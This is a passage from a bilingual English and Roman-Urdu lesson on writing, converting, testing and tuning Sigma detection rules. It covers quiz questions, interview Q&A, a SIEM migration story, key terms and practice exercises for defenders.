+<Question q="Why prefer behaviour over exact payloads?">
+<Option>It's shorter</Option>
+<Option correct>Attackers change payloads easily but behaviour is harder to avoid</Option>
+<Option>Payloads aren't logged</Option>
+<Explanation>Detect what the attack must do.</Explanation>
+</Question>
+<Question q="How should you handle a verified false positive?">
+<Option>Disable the rule</Option>
+<Option correct>Add a narrow, documented exclusion and re-test</Option>
+<Option>Lower the level to low</Option>
+<Explanation>Keep detection strength, remove only the known benign case.</Explanation>
+</Question>
+</Quiz>
+
+## Remember
+
+<Takeaways>
+<Tr>
+<En>
+
+- Sigma rules describe detections in YAML: metadata, logsource, selections, condition, level, tags.
+- pySigma backends convert rules to SPL, KQL, SQL and more; pipelines map field names.
+- Detect behaviour, not single samples, and tag rules with ATT&CK techniques.
+- Test rules on labelled events and history; tune with narrow, documented exclusions.
+- Keep rules in version control with linting and tests, and track coverage gaps.
+
+</En>
+<Ur>
+
+- Sigma rules YAML me detections bayan karte: metadata, logsource, selections, condition, level, tags.
+- pySigma backends rules ko SPL, KQL, SQL waghaira me badalte; pipelines field names jorti.
+- Rawaiya pakrein, akele samples nahi, aur rules ko ATT&CK techniques se tag karein.
+- Rules label wale events aur history par test karein; tang, documented exclusions se tune karein.
+- Rules ko linting aur tests ke saath version control me rakhein, aur coverage gaps track karein.
+
+</Ur>
+</Tr>
+</Takeaways>
+
+## Go deeper
+
+<Tr>
+<En>
+The sections below are for when you're comfortable with the basics, or getting ready for interviews.
+</En>
+<Ur>
+Neeche ke hisse tab ke liye hain jab basics achi tarah samajh aa jayen, ya interview ki tayyari ho.
+</Ur>
+</Tr>
+
+<DeepDive title="More about Sigma">
+
+**Correlation rules.** Sigma's correlation specification adds event counts, value counts and temporal sequences across rules, such as "five failures then a success", for backends that support it.
+
+**Modifiers.** Besides `endswith`, `contains` and `startswith`, there are `all` (every value must match), `re` (regular expression), `cidr` (IP ranges), `base64offset` (encoded strings) and `windash` (both `-` and `/` command-line switches).
+
+**Rule status.** `experimental` and `test` rules may be noisy; `stable` rules have been tested widely. Many teams enable stable rules first.
+
+**Detection-as-code pipelines** lint, convert, test against sample logs and deploy rules to the SIEM automatically on each merge.
+
+**Other formats.** YARA describes file and memory patterns, Suricata rules describe network traffic; Sigma covers log events.
+
+</DeepDive>
+
+<DeepDive title="Real world: the migration that kept its detections">
+
+A company moved from an on-premises SIEM to a cloud SIEM. Its 300 detection rules were written in the old product's query language, and rewriting them by hand was estimated at six months.
+
+A previous detection engineer had kept 180 of the rules as Sigma files in a Git repository, converting them for the old SIEM in CI. Those were converted for the new platform with a different backend and pipeline in a week, then tested against sample logs. The remaining 120 had to be rewritten manually, and several were found never to have worked.
+
+What they kept afterwards:
+
+1. Sigma as the only source of truth for rules that fit the format.
+2. Sample events for every rule, tested in CI.
+3. A coverage report against ATT&CK generated on each merge.
+
+</DeepDive>
+
+<DeepDive title="Security lens">
+
+- **Treat detection rules as code**: reviews, tests, versions, owners.
+- **Document every exclusion** with a reason and review date.
+- **Validate field mappings** for each platform; a silent mismatch is a blind spot.
+- **Measure rules**: alerts per week, true positive rate, last time it fired.
+- **Learn from SigmaHQ**, but tune community rules to your environment.
+
+</DeepDive>
+
+<DeepDive title="Interview questions">
+
+<QA q="What is Sigma and why use it?">
+An open, generic YAML format for detection rules on log data. It lets teams write a detection once and convert it into the query languages of many SIEMs, share rules with the community and manage rules as code.
+</QA>
+
+<QA q="Describe the structure of a Sigma rule.">
+Metadata such as title, id, status, description, author and references; a logsource with category, product or service; a detection section with named selections using field modifiers and a condition combining them; falsepositives; a level; and tags such as ATT&CK techniques.
+</QA>
+
+<QA q="How do you reduce false positives without losing detections?">
+Investigate each false positive, add a narrow exclusion based on stable, specific attributes like a full path or exact command line, document it, and re-run tests to confirm true positives still match.
+</QA>
+
+<QA q="What is a processing pipeline in pySigma?">
+A set of transformations applied during conversion, mainly mapping generic field names and log sources to the target platform's fields and tables, and sometimes adding conditions or changing values.
+</QA>
+
+<QA q="How would you test a new detection rule?">
+Build labelled malicious and benign sample events, convert the rule and run it against them, replay attack simulations in a lab, and run it on recent historical data to estimate alert volume before enabling it.
+</QA>
+
+</DeepDive>
+
+<DeepDive title="All key terms">
+
+<Terms>
+  <Term name="Sigma">Generic detection rule format.</Term>
+  <Term name="SigmaHQ">Community rule repository.</Term>
+  <Term name="Detection engineering">Building and maintaining detections.</Term>
+  <Term name="Logsource">Target log type of a rule.</Term>
+  <Term name="Selection">Named field match set.</Term>
+  <Term name="Modifier">Field comparison operator.</Term>
+  <Term name="Condition">Logic combining selections.</Term>
+  <Term name="Filter">Exclusion selection.</Term>
+  <Term name="pySigma">Python Sigma library.</Term>
+  <Term name="Backend">Platform-specific converter.</Term>
+  <Term name="Processing pipeline">Field and logsource mapping.</Term>
+  <Term name="Level">Rule severity.</Term>
+  <Term name="ATT&CK tag">Technique mapping on a rule.</Term>
+  <Term name="Detection as code">Rules managed like software.</Term>
+  <Term name="Coverage">Techniques with working detections.</Term>
+</Terms>
+
+</DeepDive>
+
+<DeepDive title="More practice">
+
+1. Add `\POWERPNT.EXE` and `\cmd.exe` to the rule and add samples to test them.
+2. Write a Sigma rule for Windows event 1102 (audit log cleared).
+3. Use the `windash` modifier to catch both `-enc` and `/enc` in a command line.
+4. Browse SigmaHQ's process_creation rules and convert one to KQL.
+5. Set up a Git repository with rules, samples and a CI job that runs the tests.
+
+</DeepDive>
+
+Next: **Endpoint Detection and Response (EDR)**: the sensors on laptops and servers that see what processes actually do.
